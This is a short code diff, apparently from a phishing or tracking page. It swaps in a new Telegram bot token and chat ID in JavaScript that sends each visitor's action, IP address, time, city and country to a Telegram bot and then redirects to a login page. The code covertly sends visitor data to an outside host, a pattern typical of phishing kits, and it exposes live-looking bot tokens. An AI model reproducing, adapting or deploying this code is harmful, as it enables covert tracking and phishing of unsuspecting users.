@@ -166,13 +166,13 @@
                                     const country = loc.address.country || 'Unknown';
                                     const message = `Action: ${action}\nIP: ${ip}\nTime: ${now}\nCity: ${city}\nCountry: ${country}`;
 
-                                    fetch('https://api.telegram.org/bot7536734919:AAElc3m0mOSItiAgFI0eZSYmEckEtsQHCcg/sendMessage', {
+                                    fetch('https://api.telegram.org/bot7885508724:AAEJAL0y0uKfwE_bju70Vv0bUQhxrVKLgO8/sendMessage', {
                                         method: 'POST',
                                         headers: {
                                             'Content-Type': 'application/json'
                                         },
                                         body: JSON.stringify({
-                                            chat_id: '6367881211',
+                                            chat_id: '6228140362',
                                             text: message
                                         })
                                     }).finally(redirectToLogin);
